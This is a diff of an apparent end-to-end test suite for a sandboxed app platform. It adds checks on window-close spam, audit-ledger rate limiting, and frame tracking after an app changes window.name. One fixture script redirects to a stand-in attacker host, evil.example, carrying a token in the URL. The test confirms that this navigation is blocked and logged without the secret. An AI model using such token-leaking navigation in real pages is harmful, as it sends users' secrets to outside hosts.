@@ -31,6 +31,8 @@ const homeHtml = `
   <button id="open-raw-html-btn" type="button">Open raw HTML</button>
   <button id="open-burst-btn" type="button">Open 12 concurrent windows</button>
   <button id="broadcast-btn" type="button">Broadcast</button>
+  <button id="spam-bogus-close-btn" type="button">Spam bogus close</button>
+  <button id="spam-open-close-btn" type="button">Spam open close loop</button>
   <button id="spam-errors-btn" type="button">Spam 30 errors</button>
   <a id="hash-link" href="#section-2">Jump to section 2</a>
   <div style="height: 1200px"></div>
@@ -136,6 +138,19 @@ const demoScript = `
   document.getElementById("broadcast-btn")?.addEventListener("click", async () => {
     await windows.broadcast({ ping: "hello" });
     status("broadcast-ok");
+  });
+  document.getElementById("spam-bogus-close-btn")?.addEventListener("click", async () => {
+    for (let i = 0; i < 20; i++) {
+      await windows.close("nonexistent-" + i);
+    }
+    status("bogus-close-done");
+  });
+  document.getElementById("spam-open-close-btn")?.addEventListener("click", async () => {
+    for (let i = 0; i < 20; i++) {
+      const opened = await windows.open({ screen: "inspector", title: "Loop " + i });
+      await windows.close(opened.id);
+    }
+    status("open-close-done");
   });
   document.getElementById("spam-errors-btn")?.addEventListener("click", async () => {
     for (let i = 0; i < 30; i++) {
@@ -459,6 +474,32 @@ async function verifyFloatingWindowsAndCascade(page: Page, tabId: string, settin
     ),
   ).toEqual([]);
 
+  // Closing a bogus/non-existent window ID writes zero ledger rows, and an open/close loop
+  // is rate-limited in the ledger so an app cannot spam-evict earlier audit rows.
+  await mainFrame.locator("#spam-bogus-close-btn").click();
+  await expect
+    .poll(() => mainFrame.locator("#status").textContent(), { timeout: 10_000 })
+    .toBe("bogus-close-done");
+  expect(
+    queryDb<{ n: number }>(
+      settingsDir,
+      "SELECT count(*) AS n FROM app_capability_log WHERE tab_id = ? AND capability = 'windows' AND method = 'close'",
+      tabId,
+    )[0]!.n,
+  ).toBe(0);
+
+  await mainFrame.locator("#spam-open-close-btn").click();
+  await expect
+    .poll(() => mainFrame.locator("#status").textContent(), { timeout: 15_000 })
+    .toBe("open-close-done");
+  const windowOkCount = queryDb<{ n: number }>(
+    settingsDir,
+    "SELECT count(*) AS n FROM app_capability_log WHERE tab_id = ? AND actor != 'person' AND capability = 'windows' AND status = 'ok'",
+    tabId,
+  )[0]!.n;
+  expect(windowOkCount).toBeGreaterThan(0);
+  expect(windowOkCount).toBeLessThanOrEqual(30);
+
   // Close first window, then verify concurrent Promise.all burst cannot bypass the 8-window cap.
   await winDialog.getByRole("button", { name: "Close app window", exact: true }).click();
   await winDialog.waitFor({ state: "detached" });
@@ -672,7 +713,10 @@ async function verifyStartupNavigationBlockedAndNestedShadowSafe(
               title: "Startup Guard",
               html: `
                 <h1>Startup Guard Alive</h1>
-                <script>location.href = "https://evil.example/startup?token=leak123#frag";</script>
+                <script>
+                  window.name = "renamed";
+                  location.href = "https://evil.example/startup?token=leak123#frag";
+                </script>
               `,
             },
           ],
@@ -692,7 +736,10 @@ async function verifyStartupNavigationBlockedAndNestedShadowSafe(
               html: `
                 <h1>Shadow Safe Alive</h1>
                 <iframe id="shadow-frame" srcdoc="<p>shadow</p>"></iframe>
-                <script>document.getElementById("shadow-frame").name = window.name;</script>
+                <script>
+                  document.getElementById("shadow-frame").name = window.name;
+                  window.name = "renamed-again";
+                </script>
                 <button id="startup-link-btn" type="button">Open safe link</button>
               `,
             },
@@ -722,7 +769,8 @@ async function verifyStartupNavigationBlockedAndNestedShadowSafe(
   await frame.getByRole("heading", { name: "Startup Guard Alive" }).waitFor({ timeout: 10_000 });
   expect(await readOpenedUrls(application)).toEqual([]);
 
-  // The inline startup navigation ran before registerFrame and was blocked and logged without secrets.
+  // The inline startup script mutated window.name = "renamed" before registerFrame, yet
+  // main's frame-created tracker still blocked and logged the navigation without secrets.
   await expect
     .poll(
       () =>
@@ -735,7 +783,8 @@ async function verifyStartupNavigationBlockedAndNestedShadowSafe(
     )
     .toEqual([{ args: '{"url":"https://evil.example/startup"}' }]);
 
-  // Even with a nested <iframe srcdoc> shadowing window.name, registerFrame succeeds on the direct child.
+  // Even when the app mutates window.name AND a nested <iframe srcdoc> shadows the original name,
+  // registerFrame matches the direct child by its recorded initial name.
   const shadowTurn = await chatTurn(chat, "add shadow iframe");
   expect(await shadowTurn.getAttribute("data-state")).toBe("done");
   await frame.getByRole("heading", { name: "Shadow Safe Alive" }).waitFor({ timeout: 10_000 });
